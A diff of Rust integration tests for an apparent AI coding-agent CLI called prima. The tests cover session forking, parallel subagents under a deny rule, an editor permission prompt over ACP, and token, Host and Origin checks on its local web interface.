+    let t = |p: &std::path::Path| std::fs::read_to_string(p.join("context/transcript.json")).unwrap();
+    assert!(t(fork).contains("first message") && t(fork).contains("second message"));
+    assert!(!t(&original).contains("second message"), "the original stays as it was");
+    assert!(!run(&["--fork", "-p", "x"]).status.success(), "--fork needs a session to copy");
+}
+
+#[test]
+fn several_tasks_start_subagents_in_parallel_each_judged_alone() {
+    if !prima_core::sandbox::available() {
+        return eprintln!("no sandbox on this system; skipped");
+    }
+    let exe = std::path::Path::new(env!("CARGO_BIN_EXE_prima")).canonicalize().unwrap().display().to_string();
+    let (port, seen) = serve(move |body, _| {
+        let first = body["messages"][0].to_string();
+        for t in ["task A", "task B"] {
+            if first.contains(t) && !first.contains("both") {
+                return sse(&[json!({"type": "text", "text": format!("did {t}")})], "end_turn");
+            }
+        }
+        match body["messages"].to_string().matches("tool_result").count() {
+            0 => sse(&[json!({"type": "tool_use", "id": "p1", "input": {"command": format!("{exe} -p 'task A' -p 'task B'")}})], "tool_use"),
+            _ => sse(&[json!({"type": "text", "text": "both done"})], "end_turn"),
+        }
+    });
+    let (_root, home, work) = setup(port);
+    let out = prima(&home, &work, "do both tasks with subagents");
+    assert!(out.status.success(), "{}", String::from_utf8_lossy(&out.stderr));
+    let seen = seen.lock().unwrap();
+    let last = seen.last().unwrap().body["messages"].to_string();
+    assert!(last.contains("=== subagent 1 of 2 (done) ===\\ndid task A") && last.contains("=== subagent 2 of 2 (done) ===\\ndid task B"), "{last}");
+    let sessions: Vec<_> = std::fs::read_dir(home.join("sessions")).unwrap().flatten().map(|e| e.path()).collect();
+    assert_eq!(sessions.len(), 3);
+    let ledgers: String = sessions.iter().map(|s| std::fs::read_to_string(s.join("state/ledger.jsonl")).unwrap()).collect();
+    assert!(ledgers.contains("prima -p \\\"task A\\\"") && ledgers.contains("prima -p \\\"task B\\\""), "{ledgers}");
+    // Outside a command there is nothing to run them in parallel.
+    let out = Command::new(env!("CARGO_BIN_EXE_prima")).args(["-p", "a", "-p", "b"]).env("PRIMA_HOME", &home).output().unwrap();
+    assert!(!out.status.success() && String::from_utf8_lossy(&out.stderr).contains("only inside a command"));
+}
+
+#[test]
+fn a_deny_rule_stops_one_parallel_task_and_not_the_other() {
+    if !prima_core::sandbox::available() {
+        return eprintln!("no sandbox on this system; skipped");
+    }
+    let exe = std::path::Path::new(env!("CARGO_BIN_EXE_prima")).canonicalize().unwrap().display().to_string();
+    let (port, seen) = serve(move |body, _| {
+        let first = body["messages"][0].to_string();
+        if first.contains("task A") && !first.contains("both") {
+            return sse(&[json!({"type": "text", "text": "did task A"})], "end_turn");
+        }
+        match body["messages"].to_string().matches("tool_result").count() {
+            0 => sse(&[json!({"type": "tool_use", "id": "p1", "input": {"command": format!("{exe} -p 'task A' -p 'task B'")}})], "tool_use"),
+            _ => sse(&[json!({"type": "text", "text": "both done"})], "end_turn"),
+        }
+    });
+    let (_root, home, work) = setup(port);
+    let cfg = home.join("config.toml");
+    let text = std::fs::read_to_string(&cfg).unwrap();
+    std::fs::write(&cfg, format!("{text}[rules]\ndeny = [\"prima -p *task B*\"]\n")).unwrap();
+    let out = prima(&home, &work, "do both tasks with subagents");
+    assert!(out.status.success(), "{}", String::from_utf8_lossy(&out.stderr));
+    let last = seen.lock().unwrap().last().unwrap().body["messages"].to_string();
+    assert!(last.contains("=== subagent 1 of 2 (done) ===\\ndid task A"), "{last}");
+    assert!(last.contains("=== subagent 2 of 2 (refused) ===\\nblocked by the deny rule"), "{last}");
+    assert!(last.contains("[exit 1"), "{last}");
+}
+
+/// `prima acp` driven as an editor would: requests in, updates and answers out.
+struct Acp {
+    child: std::process::Child,
+    stdin: std::process::ChildStdin,
+    lines: std::sync::mpsc::Receiver<Value>,
+    seen: Vec<Value>,
+}
+
+impl Acp {
+    fn start(home: &std::path::Path, args: &[&str]) -> Self {
+        let mut child = Command::new(env!("CARGO_BIN_EXE_prima"))
+            .arg("acp")
+            .args(args)
+            .env("PRIMA_HOME", home)
+            .env("ANTHROPIC_API_KEY", "sk-test-key")
+            .stdin(std::process::Stdio::piped())
+            .stdout(std::process::Stdio::piped())
+            .stderr(std::process::Stdio::inherit())
+            .spawn()
+            .unwrap();
+        let stdin = child.stdin.take().unwrap();
+        let stdout = child.stdout.take().unwrap();
+        let (tx, lines) = std::sync::mpsc::channel();
+        std::thread::spawn(move || {
+            for l in BufReader::new(stdout).lines().map_while(Result::ok) {
+                let v: Value = serde_json::from_str(&l).expect("stdout carries only JSON lines");
+                if tx.send(v).is_err() {
+                    break;
+                }
+            }
+        });
+        Self { child, stdin, lines, seen: vec![] }
+    }
+
+    fn send(&mut self, v: Value) {
+        writeln!(self.stdin, "{v}").unwrap();
+    }
+
+    /// Read until a message matches; everything read is kept in `seen`.
+    fn until(&mut self, f: impl Fn(&Value) -> bool) -> Value {
+        loop {
+            let Ok(v) = self.lines.recv_timeout(std::time::Duration::from_secs(30)) else {
+                panic!("no message within 30s; so far: {:#?}", self.seen);
+            };
+            self.seen.push(v.clone());
+            if f(&v) {
+                return v;
+            }
+        }
+    }
+
+    fn call(&mut self, id: u64, method: &str, params: Value) -> Value {
+        self.send(json!({"jsonrpc": "2.0", "id": id, "method": method, "params": params}));
+        self.until(|v| v["id"] == id && v.get("method").is_none())
+    }
+}
+
+impl Drop for Acp {
+    fn drop(&mut self) {
+        let _ = self.child.kill();
+    }
+}
+
+#[test]
+fn an_editor_runs_prima_over_acp() {
+    if !prima_core::sandbox::available() {
+        return eprintln!("no sandbox on this system; skipped");
+    }
+    let (port, _seen) = serve(|body, _| {
+        let all = body["messages"].to_string();
+        let results = all.matches("tool_result").count();
+        if all.contains("outside please") {
+            let last = body["messages"].as_array().unwrap().last().unwrap().to_string();
+            return if last.contains("outside please") {
+                sse(&[json!({"type": "tool_use", "id": "e1", "input": {"command": "echo out > ../outside.txt", "escalate": true}})], "tool_use")
+            } else {
+                sse(&[json!({"type": "text", "text": "went outside"})], "end_turn")
+            };
+        }
+        match results {
+            0 => sse(&[json!({"type": "text", "text": "Writing it."}), json!({"type": "tool_use", "id": "c1", "input": {"command": "echo hi > a.txt"}})], "tool_use"),
+            _ => sse(&[json!({"type": "text", "text": "done"})], "end_turn"),
+        }
+    });
+    let (_root, home, work) = setup(port);
+    let mut acp = Acp::start(&home, &["--mode", "ask"]);
+    let init = acp.call(0, "initialize", json!({"protocolVersion": 1, "clientCapabilities": {}, "clientInfo": {"name": "test", "version": "1"}}));
+    assert_eq!(init["result"]["protocolVersion"], 1);
+    assert_eq!(init["result"]["agentCapabilities"]["loadSession"], true);
+    let new = acp.call(1, "session/new", json!({"cwd": work, "mcpServers": []}));
+    let sid = new["result"]["sessionId"].as_str().unwrap().to_string();
+    assert_eq!(new["result"]["modes"]["currentModeId"], "ask");
+
+    let r = acp.call(2, "session/prompt", json!({"sessionId": sid, "prompt": [{"type": "text", "text": "write a.txt"}]}));
+    assert_eq!(r["result"]["stopReason"], "end_turn");
+    assert_eq!(std::fs::read_to_string(work.join("a.txt")).unwrap(), "hi\n");
+    let updates: Vec<&Value> = acp.seen.iter().filter(|v| v["method"] == "session/update").map(|v| &v["params"]["update"]).collect();
+    assert!(updates.iter().any(|u| u["sessionUpdate"] == "agent_message_chunk" && u["content"]["text"] == "Writing it."));
+    assert!(updates.iter().any(|u| u["sessionUpdate"] == "tool_call" && u["toolCallId"] == "c1" && u["kind"] == "execute"));
+    assert!(updates.iter().any(|u| u["sessionUpdate"] == "tool_call_update" && u["toolCallId"] == "c1" && u["status"] == "completed"));
+
+    // In ask mode, a command outside the sandbox is the editor's permission prompt.
+    acp.send(json!({"jsonrpc": "2.0", "id": 3, "method": "session/prompt", "params": {"sessionId": sid, "prompt": [{"type": "text", "text": "outside please"}]}}));
+    let ask = acp.until(|v| v["method"] == "session/request_permission");
+    assert_eq!(ask["params"]["toolCall"]["toolCallId"], "e1");
+    let allow = ask["params"]["options"].as_array().unwrap().iter().find(|o| o["kind"] == "allow_once").unwrap()["optionId"].clone();
+    acp.send(json!({"jsonrpc": "2.0", "id": ask["id"], "result": {"outcome": {"outcome": "selected", "optionId": allow}}}));
+    let r = acp.until(|v| v["id"] == 3 && v.get("method").is_none());
+    assert_eq!(r["result"]["stopReason"], "end_turn");
+    assert!(work.parent().unwrap().join("outside.txt").exists());
+    // A cancelled prompt is a refusal, not an approval.
+    std::fs::remove_file(work.parent().unwrap().join("outside.txt")).unwrap();
+    acp.send(json!({"jsonrpc": "2.0", "id": 4, "method": "session/prompt", "params": {"sessionId": sid, "prompt": [{"type": "text", "text": "outside please"}]}}));
+    let ask = acp.until(|v| v["method"] == "session/request_permission");
+    acp.send(json!({"jsonrpc": "2.0", "id": ask["id"], "result": {"outcome": {"outcome": "cancelled"}}}));
+    acp.until(|v| v["id"] == 4 && v.get("method").is_none());
+    assert!(!work.parent().unwrap().join("outside.txt").exists());
+
+    // Loading it again replays the conversation.
+    drop(acp);
+    let mut acp = Acp::start(&home, &[]);
+    acp.call(0, "initialize", json!({"protocolVersion": 1, "clientCapabilities": {}}));
+    let r = acp.call(1, "session/load", json!({"sessionId": sid, "cwd": work, "mcpServers": []}));
+    assert!(r.get("error").is_none(), "{r}");
+    let replayed: Vec<&Value> = acp.seen.iter().filter(|v| v["method"] == "session/update").map(|v| &v["params"]["update"]).collect();
+    assert!(replayed.iter().any(|u| u["sessionUpdate"] == "user_message_chunk" && u["content"]["text"] == "write a.txt"), "{replayed:?}");
+    assert!(replayed.iter().any(|u| u["sessionUpdate"] == "tool_call" && u["toolCallId"] == "c1"));
+    let err = acp.call(2, "nonsense/method", json!({}));
+    assert_eq!(err["error"]["code"], -32601);
+}
+
+#[test]
+fn the_web_page_speaks_acp_behind_its_token() {
+    if !prima_core::sandbox::available() {
+        return eprintln!("no sandbox on this system; skipped");
+    }
+    let (port, _seen) = serve(|body, _| match body["messages"].to_string().matches("tool_result").count() {
+        0 => sse(&[json!({"type": "tool_use", "id": "w1", "input": {"command": "echo web > w.txt"}})], "tool_use"),
+        _ => sse(&[json!({"type": "text", "text": "from the web"})], "end_turn"),
+    });
+    let (_root, home, work) = setup(port);
+    let mut child = Command::new(env!("CARGO_BIN_EXE_prima"))
+        .args(["web", "--port", "0"])
+        .current_dir(&work)
+        .env("PRIMA_HOME", &home)
+        .env("ANTHROPIC_API_KEY", "sk-test-key")
+        .stderr(std::process::Stdio::piped())
+        .spawn()
+        .unwrap();
+    let mut err = BufReader::new(child.stderr.take().unwrap());
+    let mut first = String::new();
+    err.read_line(&mut first).unwrap();
+    let url = first.trim().strip_prefix("prima web: ").unwrap().to_string();
+    let rest = url.strip_prefix("http://").unwrap();
+    let (addr, query) = rest.split_once("/?t=").unwrap();
+    let token = query.to_string();
+    let http = |req: String| -> String {
+        let mut s = std::net::TcpStream::connect(addr).unwrap();
+        s.write_all(req.as_bytes()).unwrap();
+        let mut out = String::new();
+        s.read_to_string(&mut out).unwrap();
+        out
+    };
+    assert!(http(format!("GET / HTTP/1.1\r\nHost: {addr}\r\n\r\n")).starts_with("HTTP/1.1 403"), "no token");
+    assert!(http(format!("GET /?t={token} HTTP/1.1\r\nHost: evil.example\r\n\r\n")).starts_with("HTTP/1.1 403"), "another host");
+    let page = http(format!("GET /?t={token} HTTP/1.1\r\nHost: {addr}\r\n\r\n"));
+    assert!(page.starts_with("HTTP/1.1 200") && page.contains("<title>prima</title>") && page.contains(&token));
+    let rpc = |v: Value, origin: &str| {
+        let body = v.to_string();
+        http(format!(
+            "POST /rpc HTTP/1.1\r\nHost: {addr}\r\nOrigin: {origin}\r\nX-Prima-Token: {token}\r\nContent-Type: application/json\r\nContent-Length: {}\r\n\r\n{body}",
+            body.len()
+        ))
+    };
+    assert!(rpc(json!({"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {}}), "https://evil.example").starts_with("HTTP/1.1 403"));
+    // The event stream first, then the requests; their answers come back on it.
+    let mut events = std::net::TcpStream::connect(addr).unwrap();
+    events.write_all(format!("GET /events?t={token} HTTP/1.1\r\nHost: {addr}\r\n\r\n").as_bytes()).unwrap();
+    let mut events = BufReader::new(events);
+    let mut line = String::new();
+    while !line.starts_with(": open") {
+        line.clear();
+        events.read_line(&mut line).unwrap();
+    }
+    let origin = format!("http://{addr}");
+    let mut next = |want: &dyn Fn(&Value) -> bool| -> Value {
+        loop {
+            let mut l = String::new();
+            events.read_line(&mut l).unwrap();
+            if let Some(d) = l.strip_prefix("data: ") {
+                let v: Value = serde_json::from_str(d.trim()).unwrap();
+                if want(&v) {
+                    return v;
+                }
+            }
+        }
+    };
+    assert!(rpc(json!({"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {"protocolVersion": 1}}), &origin).starts_with("HTTP/1.1 204"));
+    assert_eq!(next(&|v| v["id"] == 1)["result"]["protocolVersion"], 1);
+    rpc(json!({"jsonrpc": "2.0", "id": 2, "method": "session/new", "params": {"cwd": work, "mcpServers": []}}), &origin);
+    let sid = next(&|v| v["id"] == 2)["result"]["sessionId"].as_str().unwrap().to_string();
+    rpc(json!({"jsonrpc": "2.0", "id": 3, "method": "session/prompt", "params": {"sessionId": sid, "prompt": [{"type": "text", "text": "go"}]}}), &origin);
+    let chunk = next(&|v| v["params"]["update"]["sessionUpdate"] == "agent_message_chunk");
+    assert_eq!(chunk["params"]["update"]["content"]["text"], "from the web");
+    assert_eq!(next(&|v| v["id"] == 3)["result"]["stopReason"], "end_turn");
+    assert_eq!(std::fs::read_to_string(work.join("w.txt")).unwrap(), "web\n");
+    rpc(json!({"jsonrpc": "2.0", "id": 4, "method": "_prima/sessions", "params": {}}), &origin);
+    assert_eq!(next(&|v| v["id"] == 4)["result"]["sessions"][0]["sessionId"], sid.as_str());
+    let _ = child.kill();
+    let _ = child.wait();
+}
